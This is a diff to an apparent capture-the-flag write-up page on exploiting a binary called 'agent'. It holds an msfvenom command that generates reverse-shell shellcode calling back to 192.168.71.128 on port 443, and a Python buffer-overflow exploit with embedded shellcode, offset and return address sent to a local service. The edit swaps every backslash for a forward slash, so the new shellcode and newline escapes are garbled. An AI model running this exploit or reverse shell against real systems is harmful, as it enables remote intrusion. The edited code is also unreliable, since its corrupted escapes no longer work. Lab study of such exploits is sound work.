@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Offensive security notes for Agent Binary, with practical commands,
   exploitation workflow, validation steps, and pentesting context.
@@ -115,12 +115,12 @@ objdump -d agent | grep -i "FF D0"
 Using Metasploit to generate shellcode for a reverse shell.
 
 ```bash
-msfvenom -p linux/x86/shell_reverse_tcp LHOST=192.168.71.128 LPORT=443 -b '\x00\x0a\x0d' -f c
+msfvenom -p linux/x86/shell_reverse_tcp LHOST=192.168.71.128 LPORT=443 -b '/x00/x0a/x0d' -f c
 ```
 
 <figure><img src="../../../.gitbook/assets/image (1830).png" alt=""><figcaption></figcaption></figure>
 
-**Python Script for Operation:**\
+**Python Script for Operation:**/
 Writing a Python script to connect to the vulnerable service and exploit the buffer overflow.
 
 ```python
@@ -129,24 +129,24 @@ Writing a Python script to connect to the vulnerable service and exploit the buf
 from struct import pack
 import socket 
 
-shellcode = (b"\xbf\x11\x58\xbb\xb7\xdb\xd7\xd9\x74\x24\xf4\x58\x31\xc9"
-b"\xb1\x12\x31\x78\x12\x83\xc0\x04\x03\x69\x56\x59\x42\xb8"
-b"\xbd\x6a\x4e\xe9\x02\xc6\xfb\x0f\x0c\x09\x4b\x69\xc3\x4a"
-b"\x3f\x2c\x6b\x75\x8d\x4e\xc2\xf3\xf4\x26\x15\xab\x40\x36"
-b"\xfd\xae\x4e\x37\x45\x27\xaf\x87\xdf\x68\x61\xb4\xac\x8a"
-b"\x08\xdb\x1e\x0c\x58\x73\xcf\x22\x2e\xeb\x67\x12\xff\x89"
-b"\x1e\xe5\x1c\x1f\xb2\x7c\x03\x2f\x3f\xb2\x44")
+shellcode = (b"/xbf/x11/x58/xbb/xb7/xdb/xd7/xd9/x74/x24/xf4/x58/x31/xc9"
+b"/xb1/x12/x31/x78/x12/x83/xc0/x04/x03/x69/x56/x59/x42/xb8"
+b"/xbd/x6a/x4e/xe9/x02/xc6/xfb/x0f/x0c/x09/x4b/x69/xc3/x4a"
+b"/x3f/x2c/x6b/x75/x8d/x4e/xc2/xf3/xf4/x26/x15/xab/x40/x36"
+b"/xfd/xae/x4e/x37/x45/x27/xaf/x87/xdf/x68/x61/xb4/xac/x8a"
+b"/x08/xdb/x1e/x0c/x58/x73/xcf/x22/x2e/xeb/x67/x12/xff/x89"
+b"/x1e/xe5/x1c/x1f/xb2/x7c/x03/x2f/x3f/xb2/x44")
 
 
 offset = 168 
-payload = shellcode + b"A" * (offset - len(shellcode)) + pack("<I", 0x08048563) + b"\n"
+payload = shellcode + b"A" * (offset - len(shellcode)) + pack("<I", 0x08048563) + b"/n"
 
 s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
 s.connect(("127.0.0.1", 7788))
 s.recv(1024)
-s.send(b"48093572\n")
+s.send(b"48093572/n")
 s.recv(1024)
-s.send(b"3\n")
+s.send(b"3/n")
 s.recv(1024)
 s.send(payload)
 ```
